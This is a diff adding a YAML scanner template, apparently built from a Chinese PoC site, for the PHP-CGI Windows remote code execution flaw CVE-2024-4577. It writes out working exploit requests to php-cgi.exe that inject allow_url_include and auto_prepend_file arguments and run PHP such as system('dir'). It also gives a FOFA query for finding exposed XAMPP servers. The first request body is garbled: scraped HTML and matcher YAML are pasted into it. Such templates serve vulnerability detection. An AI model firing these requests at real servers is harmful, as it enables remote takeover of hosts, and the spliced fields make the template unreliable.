@@ -1,0 +1,137 @@
+Id:
+VulnIde: 'vuln-Tss-5159'
+Name: 'PHP-CGIWindows平台远程代码执行漏洞(CVE-2024-4577)'
+CVEId: 'CVE-2024-4577'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/php-cgi/php-cgi.exe?%add+allow_url_include%3d1+%add+auto_prepend_file%3dphp://input'
+    Headers: |-
+      REDIRECT-STATUS: 1
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      <?php echo "xxxx";?>
+      matchers:
+      - type: word
+      part: body
+      words:
+      - xxxx
+      %3C/pre%3E
+      %3Ch3%3E修复建议%3C/h3%3E
+      %3Cp%3E1、请联系厂商进行修复。%3Cbr%3E
+      2、如非必要，禁止公网访问该系统。%3Cbr%3E
+      3、设置白名单访问。%3C/p%3E
+      %3Cblockquote%3E
+      %3Cp%3E原文: %3Ca href="https://www.yuque.com/lemonlove7/wiki/vi1bt8hntlnwex50"%3Ehttps://www.yuque.com/lemonlove7/wiki/vi1bt8hntlnwex50%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      # PHP-CGI Windows平台远程代码执行漏洞(CVE-2024-4577)
+      ### 漏洞描述
+      PHP 在设计时忽略了 Windows 中的 Best-Fit 字符转换特性。当 PHP-CGI 在 Windows 平台上运行并使用特定语系（如简体中文936、繁体中文950、日文932等）时，攻击者可以构造特殊查询字符串。URL 解码后，这些字符串可能包含特定非ASCII字符，这些字符在 Windows 系统上会被映射为连字符，从而绕过 CVE-2012-1823 及 CVE-2012-2311 补丁，构造 cgi 模式的命令行参数，执行任意 PHP 代码。PHP 8.3 < 8.3.8 ，PHP 8.2 < 8.2.20 ，PHP 8.1 < 8.1.29版本受影响。
+      ### 漏洞复现
+      1、fofa
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/php-cgi/php-cgi.exe?%add+allow_url_include%3d1+%add+auto_prepend_file%3dphp://input'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/101.0.4951.54 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded
+      REDIRECT-STATUS: 1
+    PostData: |-
+      <?php system("dir");?>
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】PHP-CGIWindows平台远程代码执行漏洞(CVE-2024-4577)
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EPHP-CGI Windows平台远程代码执行漏洞(CVE-2024-4577)%3C/h1%3E
+  %3Ch3%3E漏洞描述%3C/h3%3E
+  %3Cp%3EPHP 在设计时忽略了 Windows 中的 Best-Fit 字符转换特性。当 PHP-CGI 在 Windows 平台上运行并使用特定语系（如简体中文936、繁体中文950、日文932等）时，攻击者可以构造特殊查询字符串。URL 解码后，这些字符串可能包含特定非ASCII字符，这些字符在 Windows 系统上会被映射为连字符，从而绕过 CVE-2012-1823 及 CVE-2012-2311 补丁，构造 cgi 模式的命令行参数，执行任意 PHP 代码。PHP 8.3 < 8.3.8 ，PHP 8.2 < 8.2.20 ，PHP 8.1 < 8.1.29版本受影响。%3C/p%3E
+  %3Ch3%3E漏洞复现%3C/h3%3E
+  %3Cp%3E1、fofa%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eheader="Xampps_info" || body="/xampps.jpg" || (header="location http" && header="xampp") || body="content=\"Kai Oswald Seidler" || title="XAMPP for" || title="XAMPP Version" || body="font-size: 1.2em; color: red;\">New XAMPP"
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718529080493246.png" alt="image"%3E%3Cbr%3E
+  2、隐患url，验证如下%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /php-cgi/php-cgi.exe?%add+allow_url_include%3d1+%add+auto_prepend_file%3dphp://input HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/101.0.4951.54 Safari/537.36
+  Content-Type: application/x-www-form-urlencoded
+  REDIRECT-STATUS:1
+  <?php system("dir");?>
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-7384）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107384
+  https://www.yuque.com/lemonlove7/wiki/vi1bt8hntlnwex50
+  https://www.yuque.com/lemonlove7/wiki/vi1bt8hntlnwex50%3C/a%3E%3C/p%3E
+  https://poc.xsssql.com/ueditor/php/upload/image/20240616/1718529080493246.png
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: PHP-CGIWindows平台远程代码执行漏洞(CVE-2024-4577)
+    Description: |
+      【语料描述】PHP-CGIWindows平台远程代码执行漏洞(CVE-2024-4577)
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EPHP-CGI Windows平台远程代码执行漏洞(CVE-2024-4577)%3C/h1%3E
+      %3Ch3%3E漏洞描述%3C/h3%3E
+      %3Cp%3EPHP 在设计时忽略了 Windows 中的 Best-Fit 字符转换特性。当 PHP-CGI 在 Windows 平台上运行并使用特定语系（如简体中文936、繁体中文950、日文932等）时，攻击者可以构造特殊查询字符串。URL 解码后，这些字符串可能包含特定非ASCII字符，这些字符在 Windows 系统上会被映射为连字符，从而绕过 CVE-2012-1823 及 CVE-2012-2311 补丁，构造 cgi 模式的命令行参数，执行任意 PHP 代码。PHP 8.3 < 8.3.8 ，PHP 8.2 < 8.2.20 ，PHP 8.1 < 8.1.29版本受影响。%3C/p%3E
+      %3Ch3%3E漏洞复现%3C/h3%3E
+      %3Cp%3E1、fofa%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eheader="Xampps_info" || body="/xampps.jpg" || (header="location http" && header="xampp") || body="content=\"Kai Oswald Seidler" || title="XAMPP for" || title="XAMPP Version" || body="font-size: 1.2em; color: red;\">New XAMPP"
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718529080493246.png" alt="image"%3E%3Cbr%3E
+      2、隐患url，验证如下%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /php-cgi/php-cgi.exe?%add+allow_url_include%3d1+%add+auto_prepend_file%3dphp://input HTTP/1.1
+      Host: your-ip
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/101.0.4951.54 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded
+      REDIRECT-STATUS:1
+      <?php system("dir");?>
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-7384）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-7384)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-7384). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
